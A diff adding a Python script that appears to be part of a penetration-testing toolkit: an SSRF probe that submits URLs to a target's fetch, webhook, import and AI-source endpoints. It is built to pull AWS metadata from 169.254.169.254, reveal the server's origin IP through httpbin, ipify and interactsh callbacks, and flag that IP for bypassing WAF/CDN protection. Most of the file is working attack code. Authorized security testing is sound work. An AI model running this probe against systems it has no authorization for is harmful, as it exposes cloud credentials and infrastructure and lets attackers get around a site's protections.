@@ -1,0 +1,595 @@
+#!/usr/bin/env python3
+"""SSRF probe — discovers URL input points and tests for server-side request forgery.
+
+Tests:
+  * AI knowledge base / source URL fetcher (POST /api/ai/sources with kind=url)
+  * Webhook URL configuration endpoints
+  * Import / fetch / preview endpoints that accept URLs
+  * Origin IP disclosure via httpbin.org reflection
+  * Cloud metadata endpoint reachability (169.254.169.254)
+
+Usage:
+  vapt-ssrf-probe --target <host>
+    [--base-url <url>] [--cookie <cookie>] [--token <jwt>]
+    [--paths <comma-sep-paths>]
+
+Output: ONE JSON record to stdout:
+    {"findings": [...], "trace": [...]}
+"""
+from __future__ import annotations
+
+import argparse
+import json
+import os
+import re
+import shutil
+import subprocess
+import sys
+import time
+import uuid
+from urllib.parse import urlparse, urljoin
+
+try:
+    import requests
+except Exception as e:
+    print(json.dumps({"error": f"requests not available: {e}", "findings": []}))
+    sys.exit(0)
+
+_UA = "vapt-ssrf-probe/1.0 (authorized assessment)"
+_REQ_TIMEOUT = 15
+_TOTAL_BUDGET_S = 120
+
+_HTTPBIN_URL = "https://httpbin.org/get"
+_ALT_IP_URLS = [
+    ("https://api.ipify.org?format=json", r'"ip"\s*:\s*"([^"]+)"'),
+    ("https://ifconfig.me/all.json", r'"ip_addr"\s*:\s*"([^"]+)"'),
+    ("https://httpbin.org/anything", r'"origin"\s*:\s*"([^"]+)"'),
+]
+_METADATA_URL = "http://169.254.169.254/latest/meta-data/"
+
+_URL_INPUT_ENDPOINTS = [
+    {"method": "POST", "path": "/api/ai/sources",
+     "body": lambda u: {"kind": "url", "url": u, "title": f"vapt-ssrf-test-{uuid.uuid4().hex[:8]}"},
+     "desc": "AI knowledge base URL source"},
+    {"method": "POST", "path": "/api/webhooks",
+     "body": lambda u: {"url": u, "events": ["test"]},
+     "desc": "Webhook configuration"},
+    {"method": "POST", "path": "/api/webhook-config",
+     "body": lambda u: {"url": u, "events": ["test"]},
+     "desc": "Webhook configuration"},
+    {"method": "POST", "path": "/api/import",
+     "body": lambda u: {"url": u, "type": "url"},
+     "desc": "Import from URL"},
+    {"method": "POST", "path": "/api/fetch",
+     "body": lambda u: {"url": u},
+     "desc": "URL fetch"},
+    {"method": "POST", "path": "/api/preview",
+     "body": lambda u: {"url": u},
+     "desc": "URL preview"},
+    {"method": "POST", "path": "/api/link-preview",
+     "body": lambda u: {"url": u},
+     "desc": "Link preview"},
+    {"method": "POST", "path": "/api/unfurl",
+     "body": lambda u: {"url": u},
+     "desc": "Link unfurl"},
+    {"method": "POST", "path": "/api/scrape",
+     "body": lambda u: {"url": u},
+     "desc": "Web scrape"},
+    {"method": "POST", "path": "/api/crawl",
+     "body": lambda u: {"url": u},
+     "desc": "Web crawl"},
+]
+
+
+def _in_scope(target: str, url: str) -> bool:
+    try:
+        return urlparse(url).hostname == target
+    except Exception:
+        return False
+
+
+def _base_url_from(target: str, base_url: str | None) -> str:
+    if base_url:
+        return base_url.rstrip("/")
+    return f"https://{target}"
+
+
+def _headers(token: str | None, cookie: str | None) -> dict:
+    h: dict = {"User-Agent": _UA, "Accept": "application/json"}
+    if token:
+        h["Authorization"] = f"Bearer {token}"
+    if cookie:
+        if cookie.startswith("Authorization=Bearer "):
+            h["Authorization"] = cookie.split("=", 1)[1]
+        else:
+            h["Cookie"] = cookie
+    return h
+
+
+def _get(url: str, hdrs: dict, timeout: int = _REQ_TIMEOUT) -> requests.Response | None:
+    try:
+        return requests.get(url, headers=hdrs, timeout=timeout, verify=False, allow_redirects=True)
+    except Exception:
+        return None
+
+
+def _post(url: str, body: dict, hdrs: dict, timeout: int = _REQ_TIMEOUT) -> requests.Response | None:
+    try:
+        h = {**hdrs, "Content-Type": "application/json"}
+        return requests.post(url, json=body, headers=h, timeout=timeout, verify=False, allow_redirects=True)
+    except Exception:
+        return None
+
+
+def _delete(url: str, hdrs: dict, timeout: int = _REQ_TIMEOUT) -> requests.Response | None:
+    try:
+        return requests.delete(url, headers=hdrs, timeout=timeout, verify=False, allow_redirects=True)
+    except Exception:
+        return None
+
+
+def _extract_origin_ip(text: str) -> str | None:
+    m = re.search(r'"origin"\s*:\s*"([^"]+)"', text)
+    if m:
+        return m.group(1)
+    for pattern in [r'"ip"\s*:\s*"([^"]+)"', r'"ip_addr"\s*:\s*"([^"]+)"']:
+        m = re.search(pattern, text)
+        if m:
+            return m.group(1)
+    ip4 = re.search(r'\b(\d{1,3}\.\d{1,3}\.\d{1,3}\.\d{1,3})\b', text)
+    if ip4:
+        octets = ip4.group(1).split(".")
+        if all(0 <= int(o) <= 255 for o in octets) and not ip4.group(1).startswith(("10.", "127.", "192.168.", "172.")):
+            return ip4.group(1)
+    return None
+
+
+def _extract_user_agent(text: str) -> str | None:
+    m = re.search(r'"User-Agent"\s*:\s*"([^"]+)"', text)
+    if m:
+        return m.group(1)
+    return None
+
+
+def _has_metadata_content(text: str) -> bool:
+    indicators = ["ami-id", "instance-id", "instance-type", "local-ipv4",
+                  "public-ipv4", "security-credentials", "iam"]
+    return any(ind in text.lower() for ind in indicators)
+
+
+# ── OOB callback for blind SSRF origin IP detection ───────────────────
+
+def _try_oob_origin_ip(base: str, hdrs: dict, trace: list,
+                        submit_fn: callable) -> str | None:
+    """Use interactsh OOB callback to discover origin IP from blind SSRF.
+
+    submit_fn(url, hdrs) should submit the URL to the target's SSRF
+    endpoint and return True if the submission succeeded (2xx).
+    """
+    interactsh = shutil.which("interactsh-client")
+    if not interactsh:
+        trace.append("interactsh-client not found, skipping OOB detection")
+        return None
+
+    trace.append("Starting interactsh OOB callback for origin IP detection")
+    try:
+        proc = subprocess.Popen(
+            [interactsh, "-json", "-n", "1", "-poll-interval", "3", "-no-color"],
+            stdout=subprocess.PIPE, stderr=subprocess.PIPE,
+            text=True, env={**os.environ, "HOME": os.environ.get("HOME", "/tmp")},
+        )
+    except Exception as exc:
+        trace.append(f"interactsh start failed: {exc}")
+        return None
+
+    callback_url = None
+    try:
+        deadline = time.monotonic() + 8
+        while time.monotonic() < deadline:
+            line = proc.stdout.readline()
+            if not line:
+                time.sleep(0.3)
+                continue
+            line = line.strip()
+            if not line:
+                continue
+            # interactsh-client prints the callback URL as a bare domain
+            if "." in line and not line.startswith("{") and not line.startswith("["):
+                callback_url = f"http://{line}"
+                trace.append(f"Got interactsh callback: {callback_url}")
+                break
+            try:
+                jl = json.loads(line)
+                if "url" in jl:
+                    callback_url = jl["url"]
+                    trace.append(f"Got interactsh callback: {callback_url}")
+                    break
+            except (json.JSONDecodeError, TypeError):
+                pass
+
+        if not callback_url:
+            trace.append("Could not get interactsh callback URL")
+            return None
+
+        ok = submit_fn(callback_url, hdrs)
+        if not ok:
+            trace.append("SSRF submission with callback URL failed")
+            return None
+
+        trace.append("Waiting for OOB interaction...")
+        time.sleep(8)
+
+        origin_ip = None
+        poll_deadline = time.monotonic() + 15
+        while time.monotonic() < poll_deadline:
+            line = proc.stdout.readline()
+            if not line:
+                time.sleep(1)
+                continue
+            line = line.strip()
+            if not line or not line.startswith("{"):
+                continue
+            try:
+                interaction = json.loads(line)
+                remote = interaction.get("remote-address", "") or interaction.get("remote_address", "")
+                if remote:
+                    ip = remote.split(":")[0]
+                    if ip and not ip.startswith(("10.", "127.", "192.168.")):
+                        origin_ip = ip
+                        trace.append(f"OOB interaction from IP: {origin_ip}")
+                        break
+            except (json.JSONDecodeError, TypeError):
+                pass
+
+        return origin_ip
+    finally:
+        proc.terminate()
+        try:
+            proc.wait(timeout=3)
+        except subprocess.TimeoutExpired:
+            proc.kill()
+
+
+# ── ai/sources specific helpers ────────────────────────────────────────
+
+def _try_ai_sources(base: str, hdrs: dict, trace: list) -> tuple[list, str | None]:
+    """Probe POST /api/ai/sources — the jawibly-style AI knowledge URL fetcher."""
+    findings = []
+    test_title = f"vapt-ssrf-test-{uuid.uuid4().hex[:8]}"
+    url_ep = f"{base}/api/ai/sources"
+
+    # 1. create source with httpbin URL
+    body = {"kind": "url", "url": _HTTPBIN_URL, "title": test_title}
+    trace.append(f"POST {url_ep} with httpbin URL")
+    r = _post(url_ep, body, hdrs)
+    if r is None:
+        trace.append("  → no response")
+        return findings, None
+    trace.append(f"  → {r.status_code}")
+
+    if r.status_code not in (200, 201, 202):
+        return findings, None
+
+    # extract source ID for later cleanup
+    source_id = None
+    try:
+        rj = r.json()
+        source_id = rj.get("id") or rj.get("source", {}).get("id")
+        if isinstance(rj, dict):
+            for v in rj.values():
+                if isinstance(v, dict) and "id" in v:
+                    source_id = source_id or v["id"]
+    except Exception:
+        pass
+
+    # 2. wait for server to fetch the URL, then read the source back
+    time.sleep(3)
+    content_text = ""
+    if source_id:
+        for attempt in range(4):
+            read_url = f"{base}/api/ai/sources/{source_id}"
+            trace.append(f"GET {read_url} (attempt {attempt+1})")
+            rr = _get(read_url, hdrs)
+            if rr and rr.status_code == 200:
+                content_text = rr.text
+                trace.append(f"  → 200, {len(content_text)} chars")
+                break
+            time.sleep(2)
+
+    # also check original response body
+    full_text = (r.text or "") + "\n" + content_text
+
+    origin_ip = _extract_origin_ip(full_text)
+    server_ua = _extract_user_agent(full_text)
+
+    if origin_ip:
+        evidence_parts = [f"Server fetched httpbin.org and leaked origin IP: {origin_ip}"]
+        if server_ua:
+            evidence_parts.append(f"Server User-Agent: {server_ua}")
+        findings.append({
+            "type": "ssrf_origin_ip_disclosure",
+            "severity": "critical",
+            "url": url_ep,
+            "param": "url",
+            "evidence": ". ".join(evidence_parts),
+            "confirmed": True,
+        })
+        trace.append(f"  SSRF confirmed — origin IP: {origin_ip}")
+        findings.append({
+            "type": "waf_bypass_origin_ip",
+            "severity": "high",
+            "url": url_ep,
+            "evidence": f"Origin IP {origin_ip} discovered via SSRF. "
+                        f"Direct access to this IP bypasses WAF/CDN protection.",
+            "confirmed": True,
+        })
+    elif r.status_code in (200, 201, 202):
+        findings.append({
+            "type": "ssrf_arbitrary_url_fetch",
+            "severity": "high",
+            "url": url_ep,
+            "param": "url",
+            "evidence": f"Server accepted external URL and returned {r.status_code}. "
+                        f"Content length: {len(full_text)} chars.",
+            "confirmed": True,
+        })
+        trace.append("  SSRF likely — server accepted external URL fetch")
+
+    # 3. test cloud metadata endpoint
+    meta_body = {"kind": "url", "url": _METADATA_URL, "title": f"vapt-ssrf-meta-{uuid.uuid4().hex[:8]}"}
+    trace.append(f"POST {url_ep} with metadata URL")
+    rm = _post(url_ep, meta_body, hdrs)
+    meta_source_id = None
+    if rm and rm.status_code in (200, 201, 202):
+        try:
+            mj = rm.json()
+            meta_source_id = mj.get("id") or mj.get("source", {}).get("id")
+        except Exception:
+            pass
+        time.sleep(3)
+        meta_text = ""
+        if meta_source_id:
+            rr = _get(f"{base}/api/ai/sources/{meta_source_id}", hdrs)
+            if rr and rr.status_code == 200:
+                meta_text = rr.text
+        full_meta = (rm.text or "") + "\n" + meta_text
+        if _has_metadata_content(full_meta):
+            findings.append({
+                "type": "ssrf_cloud_metadata_access",
+                "severity": "critical",
+                "url": url_ep,
+                "param": "url",
+                "evidence": "Server fetched AWS metadata endpoint (169.254.169.254) and returned cloud instance data.",
+                "confirmed": True,
+            })
+            trace.append("  CRITICAL — cloud metadata accessible via SSRF")
+        # cleanup meta source
+        if meta_source_id:
+            _delete(f"{base}/api/ai/sources/{meta_source_id}", hdrs)
+
+    # 4. cleanup test source
+    if source_id:
+        trace.append(f"DELETE {base}/api/ai/sources/{source_id} (cleanup)")
+        _delete(f"{base}/api/ai/sources/{source_id}", hdrs)
+
+    return findings, source_id
+
+
+def _try_generic_endpoint(base: str, ep: dict, hdrs: dict, trace: list) -> list:
+    """Probe a generic URL-accepting endpoint."""
+    findings = []
+    url_ep = f"{base}{ep['path']}"
+    body = ep["body"](_HTTPBIN_URL)
+
+    trace.append(f"{ep['method']} {url_ep} ({ep['desc']})")
+    r = _post(url_ep, body, hdrs)
+    if r is None:
+        trace.append("  → no response")
+        return findings
+    trace.append(f"  → {r.status_code}")
+
+    if r.status_code in (404, 405, 403, 401):
+        return findings
+
+    resp_text = r.text or ""
+    origin_ip = _extract_origin_ip(resp_text)
+    server_ua = _extract_user_agent(resp_text)
+
+    if origin_ip:
+        evidence_parts = [f"Server fetched httpbin.org via {ep['desc']} and leaked origin IP: {origin_ip}"]
+        if server_ua:
+            evidence_parts.append(f"Server User-Agent: {server_ua}")
+        findings.append({
+            "type": "ssrf_origin_ip_disclosure",
+            "severity": "critical",
+            "url": url_ep,
+            "param": "url",
+            "evidence": ". ".join(evidence_parts),
+            "confirmed": True,
+        })
+        findings.append({
+            "type": "waf_bypass_origin_ip",
+            "severity": "high",
+            "url": url_ep,
+            "evidence": f"Origin IP {origin_ip} discovered via SSRF. "
+                        f"Direct access to this IP bypasses WAF/CDN protection.",
+            "confirmed": True,
+        })
+    elif r.status_code in (200, 201, 202):
+        if len(resp_text) > 50:
+            findings.append({
+                "type": "ssrf_arbitrary_url_fetch",
+                "severity": "high",
+                "url": url_ep,
+                "param": "url",
+                "evidence": f"Server accepted external URL via {ep['desc']} "
+                            f"({r.status_code}). Response: {resp_text[:200]}",
+                "confirmed": True,
+            })
+
+    return findings
+
+
+# ── login helper (to get a token if none provided) ─────────────────────
+
+def _try_login_for_token(base: str, trace: list) -> str | None:
+    login_paths = ["/api/auth/login", "/api/login", "/auth/login", "/login"]
+    for lp in login_paths:
+        url = f"{base}{lp}"
+        trace.append(f"Probing login at {url}")
+        r = _post(url, {"email": "test@test.com", "password": "test"}, {"User-Agent": _UA})
+        if r and r.status_code not in (404, 405):
+            trace.append(f"  → {r.status_code} (login endpoint exists but test creds failed)")
+            return None
+    return None
+
+
+# ── main ───────────────────────────────────────────────────────────────
+
+def main() -> None:
+    import urllib3
+    urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+
+    ap = argparse.ArgumentParser(description="SSRF probe")
+    ap.add_argument("--target", required=True)
+    ap.add_argument("--base-url", default=None)
+    ap.add_argument("--cookie", default=os.environ.get("VAPT_WEB_LOGIN_COOKIE", ""))
+    ap.add_argument("--token", default=os.environ.get("VAPT_WEB_LOGIN_TOKEN", ""))
+    ap.add_argument("--paths", default=None, help="Comma-separated extra paths to test")
+    args = ap.parse_args()
+
+    target = args.target.strip()
+    base = _base_url_from(target, args.base_url)
+    hdrs = _headers(args.token, args.cookie)
+
+    findings: list[dict] = []
+    trace: list[str] = []
+    start = time.monotonic()
+
+    trace.append(f"SSRF probe starting against {base}")
+
+    # test the AI sources endpoint first (most common SSRF vector)
+    if time.monotonic() - start < _TOTAL_BUDGET_S:
+        ai_findings, _ = _try_ai_sources(base, hdrs, trace)
+        findings.extend(ai_findings)
+
+    # extra paths from --paths argument
+    extra_endpoints = []
+    if args.paths:
+        for p in args.paths.split(","):
+            p = p.strip()
+            if p:
+                extra_endpoints.append({
+                    "method": "POST", "path": p,
+                    "body": lambda u, _p=p: {"url": u},
+                    "desc": f"Custom endpoint {p}",
+                })
+
+    # test generic endpoints
+    all_endpoints = _URL_INPUT_ENDPOINTS[1:] + extra_endpoints  # skip ai/sources (already tested)
+    for ep in all_endpoints:
+        if time.monotonic() - start >= _TOTAL_BUDGET_S:
+            trace.append("Budget exhausted, stopping.")
+            break
+        ep_findings = _try_generic_endpoint(base, ep, hdrs, trace)
+        findings.extend(ep_findings)
+
+    # OOB origin IP detection: if we confirmed SSRF but didn't get the
+    # origin IP (blind SSRF), try interactsh callback + alt IP services.
+    has_ssrf = any(f["type"] in ("ssrf_arbitrary_url_fetch", "ssrf_origin_ip_disclosure")
+                   for f in findings)
+    has_origin = any(f["type"] in ("ssrf_origin_ip_disclosure", "waf_bypass_origin_ip")
+                     for f in findings)
+    if has_ssrf and not has_origin and time.monotonic() - start < _TOTAL_BUDGET_S:
+        trace.append("SSRF confirmed but no origin IP — trying OOB callback + alt URLs")
+        ssrf_ep = f"{base}/api/ai/sources"
+
+        def _submit_oob(callback_url: str, h: dict) -> bool:
+            body = {"kind": "url", "url": callback_url,
+                    "title": f"vapt-oob-{uuid.uuid4().hex[:8]}"}
+            r = _post(ssrf_ep, body, h)
+            return r is not None and r.status_code in (200, 201, 202)
+
+        oob_ip = _try_oob_origin_ip(base, hdrs, trace, _submit_oob)
+        if oob_ip:
+            findings.append({
+                "type": "ssrf_origin_ip_disclosure",
+                "severity": "critical",
+                "url": ssrf_ep,
+                "param": "url",
+                "evidence": f"Origin IP {oob_ip} discovered via OOB callback (interactsh). "
+                            f"Server fetched the callback URL, revealing its real IP.",
+                "confirmed": True,
+            })
+            findings.append({
+                "type": "waf_bypass_origin_ip",
+                "severity": "high",
+                "url": ssrf_ep,
+                "evidence": f"Origin IP {oob_ip} discovered via SSRF OOB callback. "
+                            f"Direct access to this IP bypasses WAF/CDN protection.",
+                "confirmed": True,
+            })
+        else:
+            # Try alternative IP-returning URLs through the SSRF
+            for alt_url, alt_pattern in _ALT_IP_URLS:
+                if time.monotonic() - start >= _TOTAL_BUDGET_S:
+                    break
+                trace.append(f"Trying alt IP URL: {alt_url}")
+                body = {"kind": "url", "url": alt_url,
+                        "title": f"vapt-ip-{uuid.uuid4().hex[:8]}"}
+                r = _post(ssrf_ep, body, hdrs)
+                if r and r.status_code in (200, 201, 202):
+                    src_id = None
+                    try:
+                        rj = r.json()
+                        src_id = rj.get("id") or rj.get("source", {}).get("id")
+                    except Exception:
+                        pass
+                    time.sleep(3)
+                    content = ""
+                    if src_id:
+                        rr = _get(f"{base}/api/ai/sources/{src_id}", hdrs)
+                        if rr and rr.status_code == 200:
+                            content = rr.text
+                    full = (r.text or "") + "\n" + content
+                    ip = _extract_origin_ip(full)
+                    if ip:
+                        findings.append({
+                            "type": "ssrf_origin_ip_disclosure",
+                            "severity": "critical",
+                            "url": ssrf_ep,
+                            "param": "url",
+                            "evidence": f"Origin IP {ip} discovered via {alt_url}. "
+                                        f"Server fetched the URL, revealing its real IP.",
+                            "confirmed": True,
+                        })
+                        findings.append({
+                            "type": "waf_bypass_origin_ip",
+                            "severity": "high",
+                            "url": ssrf_ep,
+                            "evidence": f"Origin IP {ip} discovered via SSRF. "
+                                        f"Direct access to this IP bypasses WAF/CDN protection.",
+                            "confirmed": True,
+                        })
+                        trace.append(f"  Origin IP found via {alt_url}: {ip}")
+                        break
+                    if src_id:
+                        _delete(f"{base}/api/ai/sources/{src_id}", hdrs)
+
+    # deduplicate findings by (type, url)
+    seen = set()
+    unique: list[dict] = []
+    for f in findings:
+        key = (f["type"], f["url"])
+        if key not in seen:
+            seen.add(key)
+            unique.append(f)
+
+    if not unique:
+        trace.append("No SSRF vulnerabilities found.")
+
+    print(json.dumps({"findings": unique, "trace": trace}))
+
+
+if __name__ == "__main__":
+    main()
